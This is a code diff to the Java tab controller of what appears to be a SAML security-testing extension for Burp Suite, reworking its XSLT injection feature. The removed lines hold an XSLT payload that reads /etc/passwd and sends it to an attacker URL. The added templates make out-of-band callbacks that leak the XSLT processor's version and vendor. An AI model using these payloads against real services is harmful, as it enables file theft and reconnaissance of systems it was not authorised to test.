@@ -60,6 +60,7 @@ public class SamlTabController implements ExtensionProvidedHttpRequestEditor, Ob
     public static final String XML_NOT_SUITABLE_FOR_XXE = "This XML Message is not suitable for this particular XXE attack";
     public static final String XSLT_CONTENT_APPLIED = "XSLT content applied";
     public static final String XML_NOT_SUITABLE_FOR_XSLT = "This XML Message is not suitable for this particular XSLT attack";
+    public static final String INVALID_COLLABORATOR_URL = "Invalid Collaborator URL";
     public static final String XML_COULD_NOT_SIGN = "Could not sign XML";
     public static final String XML_COULD_NOT_SERIALIZE = "Could not serialize XML";
     public static final String XML_NOT_WELL_FORMED = "XML isn't well formed or binding is not supported.";
@@ -79,6 +80,22 @@ public class SamlTabController implements ExtensionProvidedHttpRequestEditor, Ob
     private boolean editable;
     private XSWHelpers xswHelpers;
     private boolean isEdited = false;
+
+    public enum XsltAttack {
+        HTTP_CALLBACK("HTTP Callback"),
+        PROCESSOR_DETAILS_CALLBACK("Processor Details Callback");
+
+        private final String label;
+
+        XsltAttack(String label) {
+            this.label = label;
+        }
+
+        @Override
+        public String toString() {
+            return label;
+        }
+    }
 
     public SamlTabController(boolean editable, CertificateTabController certificateTabController) {
         this.certificateTabController = requireNonNull(certificateTabController, "certificateTabController");
@@ -557,44 +574,87 @@ public class SamlTabController implements ExtensionProvidedHttpRequestEditor, Ob
     }
 
     public void applyXSLT(String collabUrl) {
+        applyXSLT(collabUrl, XsltAttack.HTTP_CALLBACK);
+    }
+
+    public void applyXSLT(String collabUrl, XsltAttack attack) {
+        String updatedMessage;
+        try {
+            updatedMessage = createXSLTMessage(orgSAMLMessage, collabUrl, attack);
+        } catch (URISyntaxException | NullPointerException e) {
+            setInfoMessageText(INVALID_COLLABORATOR_URL);
+            return;
+        }
+
+        if (updatedMessage == null) {
+            setInfoMessageText(XML_NOT_SUITABLE_FOR_XSLT);
+            return;
+        }
+
+        samlMessage = updatedMessage;
+        textArea.setContents(ByteArray.byteArray(samlMessage));
+        isEdited = true;
+        setInfoMessageText(XSLT_CONTENT_APPLIED);
+    }
+
+    static String createXSLTMessage(String originalMessage, String collabUrl, XsltAttack attack) throws URISyntaxException {
         var prefixed = true;
         var transformString = "<ds:Transforms>";
 
-        int index = orgSAMLMessage.indexOf(transformString);
+        int index = originalMessage.indexOf(transformString);
         if (index == -1) {
             prefixed = false;
             transformString = "<Transforms>";
         }
 
-        index = orgSAMLMessage.indexOf(transformString);
+        index = originalMessage.indexOf(transformString);
         if (index == -1) {
-            setInfoMessageText(XML_NOT_SUITABLE_FOR_XSLT);
-            return;
+            return null;
         }
 
+        var uri = new URI(collabUrl.strip());
+        if ((!"http".equalsIgnoreCase(uri.getScheme()) && !"https".equalsIgnoreCase(uri.getScheme()))
+                || uri.getHost() == null || uri.getRawUserInfo() != null
+                || uri.getRawQuery() != null || uri.getRawFragment() != null) {
+            throw new URISyntaxException(collabUrl, "Collaborator URL must be an HTTP base URL");
+        }
+        var baseUrl = uri.toASCIIString().replaceAll("/+$", "").replace("'", "%27").replace("&", "&amp;");
+
         var prefix = prefixed ? "ds:" : "";
-        var xslt = """
-                
-                <%sTransform>
-                  <xsl:stylesheet xmlns:xsl="http://www.w3.org/1999/XSL/Transform">
-                    <xsl:template match="doc">
-                      <xsl:variable name="file" select="unparsed-text('/etc/passwd')"/>
-                      <xsl:variable name="escaped" select="encode-for-uri($file)"/>
-                      <xsl:variable name="attackerUrl" select="'%s'"/>
-                      <xsl:variable name="exploitUrl" select="concat($attackerUrl,$escaped)"/>
-                      <xsl:value-of select="unparsed-text($exploitUrl)"/>
-                    </xsl:template>
-                  </xsl:stylesheet>
-                </%sTransform>
-                """.formatted(prefix, collabUrl, prefix);
+        var xslt = switch (attack) {
+            case HTTP_CALLBACK -> """
+
+                    <%sTransform Algorithm="http://www.w3.org/TR/1999/REC-xslt-19991116">
+                      <xsl:stylesheet version="1.0" xmlns:xsl="http://www.w3.org/1999/XSL/Transform">
+                        <xsl:template match="/">
+                          <xsl:variable name="probe" select="document('%s/xslt-callback.xml')"/>
+                          <xsl:copy-of select="$probe"/>
+                        </xsl:template>
+                      </xsl:stylesheet>
+                    </%sTransform>
+                    """.formatted(prefix, baseUrl, prefix);
+            case PROCESSOR_DETAILS_CALLBACK -> """
+
+                    <%sTransform Algorithm="http://www.w3.org/TR/1999/REC-xslt-19991116">
+                      <xsl:stylesheet version="1.0" xmlns:xsl="http://www.w3.org/1999/XSL/Transform">
+                        <xsl:template match="/">
+                          <xsl:variable name="version" select="system-property('xsl:version')"/>
+                          <xsl:variable name="vendor" select="system-property('xsl:vendor')"/>
+                          <xsl:variable name="vendorUrl" select="system-property('xsl:vendor-url')"/>
+                          <xsl:variable name="safeVendor" select="translate($vendor, ' :/?&amp;=#.', '---------')"/>
+                          <xsl:variable name="safeVendorUrl" select="translate($vendorUrl, ' :/?&amp;=#.', '---------')"/>
+                          <xsl:variable name="callback" select="concat('%s/', 'version-', $version, '/vendor-', $safeVendor, '/vendor-url-', $safeVendorUrl, '.xml')"/>
+                          <xsl:copy-of select="document($callback)"/>
+                        </xsl:template>
+                      </xsl:stylesheet>
+                    </%sTransform>
+                    """.formatted(prefix, baseUrl, prefix);
+        };
 
         int substringIndex = index + transformString.length();
-        String firstPart = orgSAMLMessage.substring(0, substringIndex);
-        String secondPart = orgSAMLMessage.substring(substringIndex);
-        samlMessage = firstPart + xslt + secondPart;
-        textArea.setContents(ByteArray.byteArray(samlMessage));
-        isEdited = true;
-        setInfoMessageText(XSLT_CONTENT_APPLIED);
+        String firstPart = originalMessage.substring(0, substringIndex);
+        String secondPart = originalMessage.substring(substringIndex);
+        return firstPart + xslt + secondPart;
     }
 
     public synchronized void addMatchAndReplace(String match, String replace) {
